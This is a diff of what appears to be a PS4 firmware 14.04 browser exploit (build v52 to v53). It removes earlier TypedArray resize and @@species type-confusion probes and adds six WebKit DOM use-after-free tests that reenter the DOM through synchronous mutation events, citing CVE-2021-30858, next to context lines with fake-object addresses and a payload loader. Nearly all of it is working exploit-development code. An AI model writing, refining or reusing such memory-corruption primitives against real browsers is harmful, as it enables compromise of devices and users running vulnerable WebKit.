@@ -443,142 +443,261 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- FIXED-LENGTH TA + SPECIES TESTS (v52) ---
-    // v51 confirmed: auto-tracking TA writes land in-bounds, OOB writes dropped.
-    // Auto-tracking TAs re-check using computed length (byteLength/elementSize).
-    // BUT fixed-length TAs store length internally — might NOT update during valueOf!
-    // Also: @@species subarray might create a type-confused view.
+    // --- DOM UAF VIA SYNCHRONOUS MUTATION EVENTS (v53) ---
+    // ALL TypedArray/ArrayBuffer approaches exhausted. Pivoting to DOM.
+    // v49 confirmed: DOMNodeRemoved and DOMNodeInserted WORK on PS4 14.04.
+    // Synchronous mutation events fire DURING DOM modifications.
+    // If we modify the DOM tree inside the handler while the C++ operation
+    // is still in progress, we can cause use-after-free on DOM objects.
+    // This is CVE-2021-30858 class — well-documented for WebKit 605.1.15.
 
-    // === Test A: Fixed-length TA valueOf resize OOB ===
-    logger.info('=== Test A: fixed-length TA resize OOB ===');
-    var rabA = new ArrayBuffer(256, { maxByteLength: 256 });
-    var taA = new Uint32Array(rabA, 0, 64); // FIXED length=64
-    for (var ai = 0; ai < 64; ai++) taA[ai] = 0xAA000000 + ai;
-    logger.info('fixed taA.length=' + taA.length);
+    // === Test 1: innerHTML clear during DOMNodeRemoved ===
+    logger.info('=== Test 1: innerHTML clear during removal ===');
+    (function() {
+      var parent = document.createElement('div');
+      var children = [];
+      for (var i = 0; i < 20; i++) {
+        var c = document.createElement('span');
+        c.textContent = 'N' + i;
+        c.setAttribute('data-idx', i);
+        parent.appendChild(c);
+        children.push(c);
+      }
+      document.body.appendChild(parent);
 
-    var writeAok = false;
-    taA[48] = { valueOf: function() {
-      rabA.resize(64); // Shrink: now only 16 uint32s fit
-      return 0x41414141;
-    }};
-    // After: does taA[48] still have our value?
-    logger.info('rabA.byteLength=' + rabA.byteLength);
-    logger.info('taA.length=' + taA.length);
-    // Re-expand to read back
-    rabA.resize(256);
-    logger.info('after re-expand: taA.length=' + taA.length);
-    try {
-      var vA48 = taA[48];
-      logger.info('taA[48]=0x' + ((vA48>>>0) || vA48).toString(16));
-    } catch(e) {
-      logger.info('taA[48] err: ' + e.message);
-    }
-    // Check adjacent
-    try {
-      logger.info('taA[47]=0x' + ((taA[47]>>>0) || taA[47]).toString(16));
-      logger.info('taA[49]=0x' + ((taA[49]>>>0) || taA[49]).toString(16));
-    } catch(e) {}
-
-    // === Test A2: Fixed TA, write within new bounds ===
-    logger.info('=== Test A2: fixed TA in-bounds write ===');
-    var rabA2 = new ArrayBuffer(256, { maxByteLength: 256 });
-    var taA2 = new Uint32Array(rabA2, 0, 64);
-    taA2[10] = 0xBBBBBBBB;
-    taA2[10] = { valueOf: function() {
-      rabA2.resize(64);
-      return 0x42424242;
-    }};
-    logger.info('rabA2.byteLength=' + rabA2.byteLength + ' taA2.length=' + taA2.length);
-    // Index 10 = byte 40, within new 64-byte bounds
-    // But fixed TA might report length=0 after resize
-    try {
-      logger.info('taA2[10]=0x' + (taA2[10]>>>0).toString(16));
-    } catch(e) {
-      logger.info('taA2[10] err: ' + e.message);
-    }
-    rabA2.resize(256);
-    logger.info('after re-expand: taA2[10]=0x' + (taA2[10]>>>0).toString(16));
-
-    // === Test B: @@species subarray ===
-    logger.info('=== Test B: species subarray ===');
-    try {
-      var origGet = Object.getOwnPropertyDescriptor(Uint32Array, Symbol.species);
-      Object.defineProperty(Uint32Array, Symbol.species, {
-        configurable: true,
-        get: function() { return Float64Array; }
+      var triggered = false;
+      var childCount = parent.childNodes.length;
+      children[0].addEventListener('DOMNodeRemoved', function(evt) {
+        if (triggered) return;
+        triggered = true;
+        logger.info('DOMNodeRemoved fired for child0');
+        logger.info('parent.childNodes.length before clear=' + parent.childNodes.length);
+        parent.innerHTML = '';
+        logger.info('parent.childNodes.length after clear=' + parent.childNodes.length);
       });
 
-      var srcB = new Uint32Array([0x41414141, 0x42424242, 0x43434343, 0x44444444]);
-      logger.info('srcB: len=' + srcB.length + ' bytes=' + srcB.byteLength);
-
-      // subarray - creates a VIEW of same buffer
+      var crashed = false;
       try {
-        var sub = srcB.subarray(0);
-        logger.info('subarray: type=' + sub.constructor.name + ' len=' + sub.length + ' bytes=' + sub.byteLength);
-        logger.info('sub[0]=0x' + (sub[0]>>>0).toString(16));
-        if (sub.length > 0 && sub.constructor === Float64Array) {
-          logger.info('*** SPECIES SUBARRAY WORKED! Float64 view of Uint32 buffer! ***');
-          // Check if we can read OOB
-          try { logger.info('sub[2]=' + sub[2]); } catch(e2) { logger.info('sub[2] err: ' + e2.message); }
+        parent.removeChild(children[0]);
+        logger.info('removeChild returned OK');
+        logger.info('children[1].parentNode=' + (children[1].parentNode ? 'exists' : 'null'));
+        logger.info('children[5].parentNode=' + (children[5].parentNode ? 'exists' : 'null'));
+      } catch(e) {
+        logger.info('removeChild err: ' + e.message);
+        crashed = true;
+      }
+      logger.info('test1 triggered=' + triggered + ' crashed=' + crashed);
+      document.body.removeChild(parent);
+    })();
+
+    // === Test 2: Range with freed endpoints ===
+    logger.info('=== Test 2: Range + freed endpoints ===');
+    (function() {
+      var container = document.createElement('div');
+      var t1 = document.createTextNode('AAAA');
+      var t2 = document.createTextNode('BBBB');
+      var t3 = document.createTextNode('CCCC');
+      container.appendChild(t1);
+      container.appendChild(t2);
+      container.appendChild(t3);
+      document.body.appendChild(container);
+
+      var range = document.createRange();
+      range.setStart(t1, 0);
+      range.setEnd(t3, 4);
+
+      var rangeTriggered = false;
+      t1.addEventListener('DOMNodeRemoved', function() {
+        if (rangeTriggered) return;
+        rangeTriggered = true;
+        logger.info('range: DOMNodeRemoved for t1');
+        container.innerHTML = '';
+        logger.info('range: innerHTML cleared, t2/t3 freed');
+      });
+
+      try {
+        container.removeChild(t1);
+        logger.info('range: removeChild OK');
+      } catch(e) {
+        logger.info('range: removeChild err: ' + e.message);
+      }
+
+      try {
+        var cloned = range.cloneContents();
+        logger.info('range cloneContents=' + (cloned ? cloned.textContent : 'null'));
+      } catch(e) {
+        logger.info('range cloneContents err: ' + e.message);
+      }
+
+      try {
+        logger.info('range.startContainer=' + range.startContainer.nodeName);
+        logger.info('range.endContainer=' + range.endContainer.nodeName);
+      } catch(e) {
+        logger.info('range endpoint err: ' + e.message);
+      }
+
+      try { document.body.removeChild(container); } catch(e) {}
+    })();
+
+    // === Test 3: TreeWalker with freed nodes ===
+    logger.info('=== Test 3: TreeWalker + freed ===');
+    (function() {
+      var container = document.createElement('div');
+      for (var i = 0; i < 20; i++) {
+        var d = document.createElement('p');
+        d.textContent = 'walk' + i;
+        container.appendChild(d);
+      }
+      document.body.appendChild(container);
+
+      var walker = document.createTreeWalker(container, NodeFilter.SHOW_ELEMENT);
+      walker.firstChild();
+      walker.nextNode();
+      var current = walker.currentNode;
+      logger.info('walker at: ' + current.textContent);
+
+      var walkTriggered = false;
+      current.addEventListener('DOMNodeRemoved', function() {
+        if (walkTriggered) return;
+        walkTriggered = true;
+        logger.info('walker: clearing container');
+        container.innerHTML = '';
+      });
+
+      try {
+        container.removeChild(current);
+        logger.info('walker: removeChild OK');
+      } catch(e) {
+        logger.info('walker: removeChild err: ' + e.message);
+      }
+
+      try {
+        var next = walker.nextNode();
+        logger.info('walker.nextNode=' + (next ? next.textContent : 'null'));
+        var next2 = walker.nextNode();
+        logger.info('walker.nextNode2=' + (next2 ? next2.textContent : 'null'));
+      } catch(e) {
+        logger.info('walker err: ' + e.message);
+      }
+
+      try { document.body.removeChild(container); } catch(e) {}
+    })();
+
+    // === Test 4: replaceChild during DOMNodeRemoved ===
+    logger.info('=== Test 4: replaceChild reentry ===');
+    (function() {
+      var parent = document.createElement('div');
+      var old1 = document.createElement('span');
+      old1.textContent = 'OLD1';
+      var old2 = document.createElement('span');
+      old2.textContent = 'OLD2';
+      parent.appendChild(old1);
+      parent.appendChild(old2);
+      document.body.appendChild(parent);
+
+      var replTriggered = false;
+      old1.addEventListener('DOMNodeRemoved', function() {
+        if (replTriggered) return;
+        replTriggered = true;
+        logger.info('repl: removing old2 during old1 removal');
+        try {
+          parent.removeChild(old2);
+          logger.info('repl: old2 removed OK');
+        } catch(e) {
+          logger.info('repl: old2 remove err: ' + e.message);
+        }
+      });
+
+      try {
+        var newNode = document.createElement('span');
+        newNode.textContent = 'NEW';
+        parent.replaceChild(newNode, old1);
+        logger.info('replaceChild OK children=' + parent.childNodes.length);
+        for (var ri = 0; ri < parent.childNodes.length; ri++) {
+          logger.info('  child[' + ri + ']=' + parent.childNodes[ri].textContent);
         }
       } catch(e) {
-        logger.info('subarray err: ' + e.message);
+        logger.info('replaceChild err: ' + e.message);
       }
 
-      // slice - creates a COPY
-      try {
-        var sliced = srcB.slice(0);
-        logger.info('slice: type=' + sliced.constructor.name + ' len=' + sliced.length + ' bytes=' + sliced.byteLength);
-      } catch(e) {
-        logger.info('slice err: ' + e.message);
-      }
+      try { document.body.removeChild(parent); } catch(e) {}
+    })();
 
-      // filter
-      try {
-        var filt = srcB.filter(function() { return true; });
-        logger.info('filter: type=' + filt.constructor.name + ' len=' + filt.length + ' bytes=' + filt.byteLength);
-      } catch(e) {
-        logger.info('filter err: ' + e.message);
-      }
+    // === Test 5: adoptNode during DOMNodeRemoved ===
+    logger.info('=== Test 5: adoptNode during removal ===');
+    (function() {
+      var container = document.createElement('div');
+      var target = document.createElement('div');
+      target.innerHTML = '<b>T1</b><i>T2</i><u>T3</u>';
+      container.appendChild(target);
+      document.body.appendChild(container);
 
-      // Restore
-      if (origGet) {
-        Object.defineProperty(Uint32Array, Symbol.species, origGet);
-      }
-    } catch(e) {
-      logger.info('species test err: ' + e.message);
-    }
-
-    // === Test C: species map/filter size confusion ===
-    logger.info('=== Test C: species size confusion ===');
-    try {
-      Object.defineProperty(Uint8Array, Symbol.species, {
-        configurable: true,
-        get: function() { return Float64Array; }
-      });
-      // Uint8Array of 8 bytes → map → Float64Array of 8 elements = 64 bytes
-      // But data comes from 8 uint8 values → allocated Float64Array[8] is bigger
-      var src8 = new Uint8Array([1, 2, 3, 4, 5, 6, 7, 8]);
-      var mapped8 = src8.map(function(x) { return x; });
-      logger.info('Uint8→Float64 map: type=' + mapped8.constructor.name + ' len=' + mapped8.length + ' bytes=' + mapped8.byteLength);
-      // Check if the extra bytes contain heap data
-      var dv8 = new DataView(mapped8.buffer);
-      for (var di = 0; di < Math.min(mapped8.byteLength, 64); di += 8) {
-        var lo8 = dv8.getUint32(di, true);
-        var hi8 = dv8.getUint32(di+4, true);
-        if (lo8 !== 0 || hi8 !== 0) {
-          logger.info('  offset ' + di + ': lo=0x' + lo8.toString(16) + ' hi=0x' + (hi8>>>0).toString(16));
+      var adoptTriggered = false;
+      target.addEventListener('DOMNodeRemoved', function() {
+        if (adoptTriggered) return;
+        adoptTriggered = true;
+        logger.info('adopt: adopting target into new doc');
+        try {
+          var newDoc = document.implementation.createHTMLDocument('');
+          newDoc.body.appendChild(document.adoptNode(target));
+          logger.info('adopt: target moved to new doc, children=' + target.childNodes.length);
+        } catch(e) {
+          logger.info('adopt err: ' + e.message);
         }
-      }
-      Object.defineProperty(Uint8Array, Symbol.species, {
-        configurable: true,
-        get: function() { return Uint8Array; }
       });
-    } catch(e) {
-      logger.info('species size err: ' + e.message);
-    }
 
-    throw new Error('v52 fixed-TA + species test complete');
+      try {
+        container.removeChild(target);
+        logger.info('adopt: removeChild returned');
+        logger.info('adopt: target.parentNode=' + (target.parentNode ? target.parentNode.nodeName : 'null'));
+      } catch(e) {
+        logger.info('adopt: removeChild err: ' + e.message);
+      }
+
+      try { document.body.removeChild(container); } catch(e) {}
+    })();
+
+    // === Test 6: DOMNodeInserted during insertBefore ===
+    logger.info('=== Test 6: DOMNodeInserted reentry ===');
+    (function() {
+      var parent = document.createElement('div');
+      var ref = document.createElement('span');
+      ref.textContent = 'REF';
+      parent.appendChild(ref);
+      document.body.appendChild(parent);
+
+      var insTriggered = 0;
+      var newNodes = [];
+      for (var ni = 0; ni < 5; ni++) {
+        var nn = document.createElement('span');
+        nn.textContent = 'INS' + ni;
+        newNodes.push(nn);
+      }
+
+      newNodes[0].addEventListener('DOMNodeInserted', function() {
+        insTriggered++;
+        logger.info('DOMNodeInserted fired #' + insTriggered);
+        if (insTriggered === 1) {
+          try {
+            parent.removeChild(ref);
+            logger.info('ins: removed ref during insert');
+          } catch(e) {
+            logger.info('ins: remove ref err: ' + e.message);
+          }
+        }
+      });
+
+      try {
+        parent.insertBefore(newNodes[0], ref);
+        logger.info('insertBefore OK children=' + parent.childNodes.length);
+      } catch(e) {
+        logger.info('insertBefore err: ' + e.message);
+      }
+
+      try { document.body.removeChild(parent); } catch(e) {}
+    })();
+
+    throw new Error('v53 DOM UAF test complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
@@ -1599,7 +1718,7 @@ async function load_payload() {
 // ============================================================
 async function main() {
   logger.init();
-  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v52 ===');
+  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v53 ===');
 
   try {
     version.init();
